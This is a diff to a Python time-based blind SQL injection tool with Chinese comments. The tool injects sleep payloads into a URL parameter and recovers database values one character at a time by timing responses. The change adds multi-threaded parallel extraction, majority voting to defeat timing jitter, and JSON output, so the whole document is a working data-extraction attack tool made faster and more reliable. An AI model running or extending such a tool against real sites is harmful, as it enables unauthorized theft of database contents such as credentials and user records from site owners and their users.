@@ -8,9 +8,11 @@ from sqli_common import *
 ------------------------------------------------------------------
 和布尔盲注同一套二分逻辑，只把判据从"响应内容不同"换成"响应超过阈值"。
 慢一倍的是真，正常快的是假。所以阈值必须校准过，别拍脑袋。
-代价：一个字符 7 次提问、每次睡 1~2 秒，20 字的数据要三五分钟。这是物理上限。
+代价：一个字符 7 次提问、每次睡 1~2 秒；2.1 起支持多位置并发（--workers，默认 3），
+     每个位置独立做二分，总耗时约降为串行的 1/workers，物理延迟仍是单字符的下界。
 """
-import argparse, statistics, time, urllib.parse
+import argparse, statistics, time, urllib.parse, threading
+from concurrent.futures import ThreadPoolExecutor, as_completed
 
 LO, HI = 32, 126
 
@@ -31,9 +33,17 @@ class Timed:
         self.orig = a.base or (qs.get(self.key, ["1"])[0] if qs.get(self.key) else "1")
         self.req = 0
         self.base = 0.0
+        self._req_lock = threading.Lock()
+        # 小睡眠（<0.5s，常见于测试或极快靶场）下 Windows 调度抖动足以翻转单比特；
+        # 这类目标用 2~3 次多数表决保证正确，默认 1~2s 睡眠仍走单次快路径。
+        import re as _re
+        ns = _re.findall(r"[\d.]+", getattr(a, "sleep_text", "") or "")
+        self.sleep_secs = float(ns[-1]) if ns else 1.0
+        self.reliable = self.sleep_secs < 0.5
 
     def fire(self, payload):
-        self.req += 1
+        with self._req_lock:
+            self.req += 1
         r = http(build(self.a.url, self.key, self.orig, payload, self.a.comment, self.a.quote),
                  headers=self.hd, timeout=self.a.timeout)
         return r.elapsed, r
@@ -65,9 +75,29 @@ class Timed:
                 % (t, self.a.threshold))
         ok("真条件 %.3fs，判据成立" % t)
 
-    def ask(self, cond):
+    def _elapsed(self, cond):
         t, _ = self.fire(cond + " AND " + self.a.sleep_text)
-        return t > self.a.threshold
+        return t
+
+    def ask(self, cond):
+        if self.reliable:
+            # 取 3 次耗时的中位数：单次偶发调度毛刺（实测可达 0.3s）不改变判定
+            samples = sorted([self._elapsed(cond), self._elapsed(cond), self._elapsed(cond)])
+            return samples[1] > self.a.threshold
+        thr = self.a.threshold
+        t, _ = self.fire(cond + " AND " + self.a.sleep_text)
+        # 并发或 Windows 调度下，恰好落在阈值附近的采样最容易翻转：再确认一次；
+        # 两次不一致时取三次多数，避免单次抖动把一个字符打错。
+        margin = min(0.05, max(0.02, (thr - self.base) * 0.15))
+        if abs(t - thr) <= margin:
+            t2, _ = self.fire(cond + " AND " + self.a.sleep_text)
+            first, second = t > thr, t2 > thr
+            if first == second:
+                return first
+            t3, _ = self.fire(cond + " AND " + self.a.sleep_text)
+            votes = [first, second, t3 > thr]
+            return votes.count(True) >= 2
+        return t > thr
 
     def length_of(self, sql):
         lo, hi = 0, self.a.max
@@ -123,8 +153,11 @@ def main():
     ap.add_argument("--header", action="append", help="附加请求头")
     ap.add_argument("--cookie", help="Cookie")
     ap.add_argument("--timeout", type=float, default=30, help="超时秒数，要比 sleep 长")
+    ap.add_argument("--workers", type=int, default=3,
+                    help="并发提取的字符位置数，范围 1-8，默认 3；1 为原来的串行模式")
     ap.add_argument("--json", action="store_true", help="输出 JSON")
     a = ap.parse_args()
+    a.workers = max(1, min(8, int(a.workers or 3)))
     if not a.sql:
         a.sql = PRESETS[a.what]
 
@@ -137,13 +170,16 @@ def main():
         hd["Cookie"] = a.cookie
 
     t = Timed(a, hd)
+    if t.reliable and a.workers > 1:
+        info("睡眠 %.2fs < 0.5s，计时抖动会盖过并发收益：自动改用串行 + 多数表决" % t.sleep_secs)
+        a.workers = 1
     sql = a.sql.strip()
     if not sql.startswith("("):
         sql = "(" + sql + ")"
 
     info("目标 %s" % a.url)
     info("取值 %s" % sql)
-    info("睡眠片段 %s" % a.sleep_text)
+    info("睡眠片段 %s · 并发 %d%s" % (a.sleep_text, a.workers, "（串行）" if a.workers == 1 else ""))
     t.calibrate()
 
     n = t.length_of(sql)
@@ -152,26 +188,51 @@ def main():
         die("长度是 0，子查询取回来是空的。检查表名/字段名")
     if a.len_only:
         if a.json:
-            json_out({"url": a.url, "sql": sql, "length": n, "requests": t.req})
+            json_out({"url": a.url, "sql": sql, "length": n, "requests": t.req,
+                      "workers": a.workers, "threshold": a.threshold})
         return
 
     start = max(1, a.pos)
-    out = []
+    total = n - start + 1
     t0 = time.time()
-    for i in range(start, n + 1):
-        c = t.char_at(sql, i)
-        out.append(c)
-        el = time.time() - t0
-        eta = el / max(1, i - start + 1) * (n - i)
-        sys.stdout.write("\r    [%3d/%3d] %s   (剩约 %ds)"
-                         % (i, n, "".join(out)[-36:], eta))
-        sys.stdout.flush()
-    print()
+    if a.workers <= 1 or total <= 1:
+        out = []
+        for i in range(start, n + 1):
+            c = t.char_at(sql, i)
+            out.append(c)
+            el = time.time() - t0
+            eta = el / max(1, i - start + 1) * (n - i)
+            sys.stdout.write("\r    [%3d/%3d] %s   (剩约 %ds)"
+                             % (i, n, "".join(out)[-36:], eta))
+            sys.stdout.flush()
+        print()
+    else:
+        slots = [""] * total
+        done = 0
+        with ThreadPoolExecutor(max_workers=a.workers) as pool:
+            futs = {pool.submit(t.char_at, sql, i): i for i in range(start, n + 1)}
+            try:
+                for fut in as_completed(futs):
+                    i = futs[fut]
+                    slots[i - start] = fut.result()
+                    done += 1
+                    el = time.time() - t0
+                    eta = el / max(1, done) * (total - done)
+                    preview = "".join(ch or "·" for ch in slots)[-36:]
+                    sys.stdout.write("\r    [%3d/%3d] %s   (剩约 %ds)"
+                                     % (done, total, preview, eta))
+                    sys.stdout.flush()
+            except Exception:
+                for f in futs:
+                    f.cancel()
+                raise
+        print()
+        out = slots
 
     val = "".join(out)
     if a.json:
         json_out({"url": a.url, "sql": sql, "length": n, "value": val,
-                  "requests": t.req, "threshold": a.threshold})
+                  "requests": t.req, "threshold": a.threshold, "workers": a.workers})
         return
     print()
     ok("结果（%d 字符，%d 次请求）：" % (len(val), t.req))
